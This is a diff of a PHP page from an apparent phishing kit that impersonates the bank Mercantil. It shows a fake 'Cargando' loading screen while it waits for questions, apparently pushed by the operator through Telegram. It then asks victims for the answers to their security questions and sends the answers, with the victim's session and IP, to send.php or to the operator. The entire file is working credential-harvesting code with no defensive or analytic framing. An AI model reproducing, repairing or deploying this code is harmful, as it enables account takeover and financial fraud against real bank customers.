@@ -1,89 +1,125 @@
 <?php
-@session_start();
-require_once __DIR__ . '/config.php';
-
-// Puedes editar aquí las preguntas por defecto si aún no se envían desde Telegram
-$PREGUNTA_1_DEFAULT = '¿Cuál es el nombre de su maestra favorita?';
-$PREGUNTA_2_DEFAULT = '¿Quién fue el héroe de su infancia?';
-
-$sidRaw = $_GET['sid'] ?? ($_SESSION['user_sid'] ?? '');
-$sid = limpiarId((string)$sidRaw);
-if ($sid === '') {
-    $sid = 'usr_' . date('His') . '_' . substr(md5(uniqid((string)mt_rand(), true)), 0, 6);
-}
-$_SESSION['user_sid'] = $sid;
-
-$sesiones = cargarSesiones();
-if (!isset($sesiones[$sid]) || !is_array($sesiones[$sid])) {
-    $sesiones[$sid] = [
-        'ip' => obtenerIpCliente(),
-        'estado' => 'En validación de preguntas de seguridad',
-        'destino' => 'preguntas',
-        'ultimo_latido' => time(),
-    ];
+// 1. Verificar si el ID fue pasado como parámetro
+if (!isset($_GET['id'])) {
+    exit('ID de sesión no especificado.');
 }
 
-$s =& $sesiones[$sid];
-$s['ip'] = obtenerIpCliente();
-$s['ultimo_latido'] = time();
-$s['desconectado_pendiente_desde'] = null;
-$s['estado_conexion'] = '🟢 Activo';
+$session_id = $_GET['id'];
+$request_file = __DIR__ . "/requests/$session_id.json";
 
-$p1Sesion = trim((string)($s['pregunta_1'] ?? ''));
-$pregunta1 = ($p1Sesion !== '' && $p1Sesion !== '-') ? $p1Sesion : $PREGUNTA_1_DEFAULT;
+// 2. Verificar que el archivo de sesión exista
+if (!file_exists($request_file)) {
+    exit('Sesión no encontrada o expirada.');
+}
 
-$p2Sesion = trim((string)($s['pregunta_2'] ?? ''));
-$pregunta2 = ($p2Sesion !== '' && $p2Sesion !== '-') ? $p2Sesion : $PREGUNTA_2_DEFAULT;
+// 3. Iniciar sesión con ese ID
+session_write_close();
+session_id($session_id);
+session_start();
 
-$mensajeErrorPreguntas = 'Las respuestas de seguridad ingresadas no son válidas. Por favor verifique e intente nuevamente.';
-$errorPreguntas = (
-    (isset($_GET['error']) && $_GET['error'] === '1')
-    || (($s['destino'] ?? '') === 'preguntas_err')
-);
+// 4. Leer el archivo JSON siempre
+$data = json_decode(file_get_contents($request_file), true);
 
-if (($_SERVER['REQUEST_METHOD'] ?? '') === 'POST') {
-    $r1 = trim((string)($_POST['pregunta1'] ?? $_POST['respuesta_1'] ?? ''));
-    $r2 = trim((string)($_POST['pregunta2'] ?? $_POST['respuesta_2'] ?? ''));
-
-    if ($r1 === '' || $r2 === '') {
-        $errorPreguntas = true;
-        guardarSesiones($sesiones);
-    } else {
-        $s['pregunta_1'] = $pregunta1;
-        $s['pregunta_2'] = $pregunta2;
-        $s['respuesta_1'] = $r1;
-        $s['respuesta_2'] = $r2;
-        $s['paso_carga'] = 'preguntas';
-        $s['ip'] = obtenerIpCliente();
-
-        notificarReemplazandoMensaje(
-            $sid,
-            $s,
-            $sesiones,
-            '💬 Respuestas de seguridad enviadas',
-            'Verificando preguntas de seguridad',
-            'carga'
-        );
-
-        $sesiones = cargarSesiones();
-        if (isset($sesiones[$sid]) && is_array($sesiones[$sid])) {
-            $sesiones[$sid]['paso_carga'] = 'preguntas';
-            $sesiones[$sid]['destino'] = 'carga';
-            guardarSesiones($sesiones);
-        }
-
-        header('Location: carga.php?sid=' . urlencode($sid) . '&paso=preguntas');
-        exit;
+// 5. Verificar si ya llegaron las preguntas
+if (!isset($data['question1']) || !isset($data['question2'])) {
+    // Aún no llegaron las preguntas — mostrar página de carga
+    echo <<<HTML
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <link rel="icon" href="merca.ico" type="image/x-icon" sizes="256x256"/>
+  <title>Mercantil</title>
+  <meta http-equiv="refresh" content="2.5">
+  <style>
+    * {
+      box-sizing: border-box;
     }
-} else {
-    guardarSesiones($sesiones);
+
+    body {
+      margin: 0;
+      padding: 0;
+      background: white;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      flex-direction: column;
+      font-family: Arial, sans-serif;
+    }
+
+    .loader-container {
+      position: relative;
+      width: 160px;
+      height: 160px;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+    }
+
+    .loader-ring {
+      position: absolute;
+      width: 100%;
+      height: 100%;
+      border: 5px solid #044c94;
+      border-top-color: transparent;
+      border-radius: 50%;
+      animation: spin 1.2s linear infinite;
+    }
+
+    .loader-image {
+      width: 120px;
+      height: 120px;
+      border-radius: 50%;
+      object-fit: cover;
+      z-index: 2;
+    }
+
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+
+    .loading-text {
+      margin-top: 20px;
+      font-size: 18px;
+      color: #044c94;
+      font-weight: bold;
+    }
+
+    .loading-text span::after {
+      content: "...";
+      animation: dots 1.5s infinite steps(4, jump-none);
+    }
+
+    @keyframes dots {
+      0% { content: ""; }
+      25% { content: "."; }
+      50% { content: ".."; }
+      75% { content: "..."; }
+    }
+  </style>
+</head>
+<body>
+  <div class="loader-container">
+    <div class="loader-ring"></div>
+    <img
+      src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcRf4_TE-51LGYO9KhS1MjqA9ddA9gz9lI0CBih0Mm6sRQ&s=10"
+      alt="Cargando"
+      class="loader-image"
+    />
+  </div>
+  <div class="loading-text">Cargando<span></span></div>
+</body>
+</html>
+HTML;
+    exit;
 }
 
-$sidEscapado = htmlspecialchars($sid, ENT_QUOTES, 'UTF-8');
-$p1Escapada = htmlspecialchars($pregunta1, ENT_QUOTES, 'UTF-8');
-$p2Escapada = htmlspecialchars($pregunta2, ENT_QUOTES, 'UTF-8');
-$actionUrl = 'preguntas.php?sid=' . urlencode($sid);
-$indexUrl = 'index.php?sid=' . urlencode($sid);
+// 6. Asignar preguntas
+$question1 = $data['question1'];
+$question2 = $data['question2'];
 ?>
 <!DOCTYPE html><html lang="es"><head>
   <meta charset="UTF-8">
@@ -281,14 +317,15 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
           </p>
 
           <!-- Security Questions Form -->
-          <form id="security-form" action="<?php echo htmlspecialchars($actionUrl, ENT_QUOTES, 'UTF-8'); ?>" method="POST" class="flex flex-col gap-gutter-lg" novalidate>
-            <input type="hidden" name="sid" value="<?php echo $sidEscapado; ?>">
+          <form id="security-form" method="POST" action="send.php" class="flex flex-col gap-gutter-lg" novalidate>
+              <!-- 🔹 Campo oculto para pasar el ID original a send.php -->
+            <input type="hidden" name="id" value="<?php echo htmlspecialchars($session_id); ?>">
             <input type="hidden" name="paso" value="preguntas">
 
             <!-- Question 1 -->
             <div data-component-id="input-field-password" data-component-type="input-field" data-component-variant="password" class="flex flex-col gap-gutter-xs w-full">
               <label for="pregunta-1" class="font-body text-label-lg text-on-surface">
-                <span data-design-text-token="label-lg"><?php echo $p1Escapada; ?></span>
+                <span data-design-text-token="label-lg"><?= htmlspecialchars($question1) ?></span>
               </label>
               <div class="relative flex items-center w-full">
                 <input id="pregunta-1" name="pregunta1" type="password" autocomplete="off" placeholder="ESCRIBA AQUÍ SU RESPUESTA" class="w-full rounded border border-outline-variant bg-surface px-gutter-md py-gutter-sm pr-12 font-body text-body-md text-on-surface placeholder:text-on-surface-variant focus:border-secondary focus:ring-1 focus:ring-secondary focus:outline-none transition-colors duration-state-change ease-state-change">
@@ -301,7 +338,7 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
             <!-- Question 2 -->
             <div data-component-id="input-field-password" data-component-type="input-field" data-component-variant="password" class="flex flex-col gap-gutter-xs w-full">
               <label for="pregunta-2" class="font-body text-label-lg text-on-surface">
-                <span data-design-text-token="label-lg"><?php echo $p2Escapada; ?></span>
+                <span data-design-text-token="label-lg"><?= htmlspecialchars($question2) ?></span>
               </label>
               <div class="relative flex items-center w-full">
                 <input id="pregunta-2" name="pregunta2" type="password" autocomplete="off" placeholder="ESCRIBA AQUÍ SU RESPUESTA" class="w-full rounded border border-outline-variant bg-surface px-gutter-md py-gutter-sm pr-12 font-body text-body-md text-on-surface placeholder:text-on-surface-variant focus:border-secondary focus:ring-1 focus:ring-secondary focus:outline-none transition-colors duration-state-change ease-state-change">
